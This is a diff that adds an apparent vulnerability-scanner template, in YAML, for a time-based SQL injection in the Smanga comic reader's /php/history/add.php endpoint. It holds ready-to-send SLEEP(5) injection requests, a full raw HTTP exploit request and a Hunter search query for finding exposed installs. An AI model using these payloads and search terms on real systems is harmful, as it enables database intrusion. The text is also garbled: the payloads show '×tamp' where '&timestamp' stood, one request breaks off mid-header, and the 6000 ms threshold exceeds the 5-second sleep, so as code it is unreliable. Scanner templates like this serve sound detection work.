@@ -1,0 +1,102 @@
+Id:
+VulnIde: 'vuln-Tss-0373-3'
+Name: 'Smanga mediaId存在SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/php/history/add.php'
+    Headers: |-
+      Cookie: thinkphp_show_page_trace=0|0
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      chapterCover=1&chapterId=1' AND (SELECT 6064 FROM (SELECT(1))bcUs) AND 'IwYx'='IwYx&chapterName=1&chatpterPath=1&chaptertype=image&keyword=1&mangaCover=undefined&mangaId=1&mangaName=&mediaId=1×tamp=12123123&userId=1
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: POST
+    Url: '/php/history/add.php'
+    Headers: |-
+      Cookie: thinkphp_show_page_trace=0|0
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      chapterCover=1&chapterId=1' AND (SELECT 6064 FROM (SELECT(SLEEP(5)))bcUs) AND 'IwYx'='IwYx&chapterName=1&chatpterPath=1&chaptertype=image&keyword=1&mangaCover=undefined&mangaId=1&mangaName=&mediaId=1×tamp=12123123&userId=1
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 6000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】一、漏洞简介
+
+  Smanga无需配置，docker直装的漫画流媒体阅读工具。以emby plex为灵感，为解决漫画阅读需求而开发的漫画阅读器。Smanga mediaId存在SQL注入漏洞.
+
+  二、影响版本
+
+  Smanga
+
+  三、资产测绘
+
+  hunter
+
+  web.title=="smanga"
+
+  特征
+
+
+
+
+
+  四、漏洞复现
+
+
+  POST /php/history/add.php HTTP/1.1
+  Host: 
+  Cache-Control: max-age=0
+  Upgrade-Insecure-Requests: 1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/110.0.0.0 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9,ak;q=0.8
+  Cookie: thinkphp_show_page_trace=0|0
+  Connection: close
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 196
+
+  chapterCover=1&chapterId=1' AND (SELECT 6064 FROM (SELECT(SLEEP(5)))bcUs) AND 'IwYx'='IwYx&chapterName=1&chatpterPath=1&chaptertype=image&keyword=1&mangaCover=undefined&mangaId=1&mangaName=&mediaId=1×tamp=12123123&userId=1
+
+
+
+
+
+  sqlmap
+
+
+  POST /php/history/add.php HTTP/1.1
+  Host: 
+  Cache-Control: max-age=0
+  Upgrade-Insecure-Requests: 1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/110.0.0.0 Safari/537.36
+  Accept: te
+  【判定依据（耗时基线）】第二步带延时 payload（`SLEEP(5)`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-5309）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
